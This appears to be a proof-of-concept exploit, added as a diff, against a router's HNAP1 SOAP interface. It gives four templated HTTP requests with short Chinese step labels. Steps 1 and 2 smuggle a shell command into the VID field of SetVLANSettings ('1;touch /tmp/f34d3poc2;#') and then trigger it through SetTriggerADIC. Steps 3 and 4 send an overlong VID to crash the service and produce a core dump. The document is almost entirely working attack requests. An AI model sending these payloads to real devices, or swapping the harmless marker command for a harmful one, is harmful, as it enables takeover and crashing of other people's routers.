@@ -1,0 +1,40 @@
+[Step 1] 注入面：VID=1;touch /tmp/f34d3poc2;#
+POST /HNAP1/ HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml
+Accept: text/xml
+Cookie: uid={{HNAP_UID}}
+HNAP_AUTH: {{HNAP_AUTH}}
+Content-Length: 958
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><SetVLANSettings xmlns="http://purenetworks.com/HNAP1/"><Enabled>true</Enabled><PriorityEnabled>false</PriorityEnabled><ISPName>x</ISPName><VLANIDInfoLists><VLANID><VID>1;touch /tmp/f34d3poc2;#</VID><Priority>0</Priority></VLANID><VLANID><VID>2</VID><Priority>0</Priority><VendorClass>x</VendorClass></VLANID><VLANID><VID>3</VID><Priority>0</Priority><VendorClass>x</VendorClass></VLANID></VLANIDInfoLists><VLANRuleInfoLists><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule></VLANRuleInfoLists></SetVLANSettings></soap:Body></soap:Envelope>
+[Step 2] 触发 SetTriggerADIC（标记文件落地）
+POST /HNAP1/ HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml
+Accept: text/xml
+Cookie: uid={{HNAP_UID}}
+HNAP_AUTH: {{HNAP_AUTH}}
+Content-Length: 250
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><SetTriggerADIC xmlns="http://purenetworks.com/HNAP1/"><TriggerADIC>true</TriggerADIC></SetTriggerADIC></soap:Body></soap:Envelope>
+[Step 3] 溢出面：VID 超长纯字母数字
+POST /HNAP1/ HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml
+Accept: text/xml
+Cookie: uid={{HNAP_UID}}
+HNAP_AUTH: {{HNAP_AUTH}}
+Content-Length: 1085
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><SetVLANSettings xmlns="http://purenetworks.com/HNAP1/"><Enabled>true</Enabled><PriorityEnabled>false</PriorityEnabled><ISPName>x</ISPName><VLANIDInfoLists><VLANID><VID>1DDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDD</VID><Priority>0</Priority></VLANID><VLANID><VID>2</VID><Priority>0</Priority><VendorClass>x</VendorClass></VLANID><VLANID><VID>3</VID><Priority>0</Priority><VendorClass>x</VendorClass></VLANID></VLANIDInfoLists><VLANRuleInfoLists><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule><VLANRule><ServiceMapping>LAN1</ServiceMapping></VLANRule></VLANRuleInfoLists></SetVLANSettings></soap:Body></soap:Envelope>
+[Step 4] 触发 SetTriggerADIC（预期500+core）
+POST /HNAP1/ HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml
+Accept: text/xml
+Cookie: uid={{HNAP_UID}}
+HNAP_AUTH: {{HNAP_AUTH}}
+Content-Length: 250
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><SetTriggerADIC xmlns="http://purenetworks.com/HNAP1/"><TriggerADIC>true</TriggerADIC></SetTriggerADIC></soap:Body></soap:Envelope>
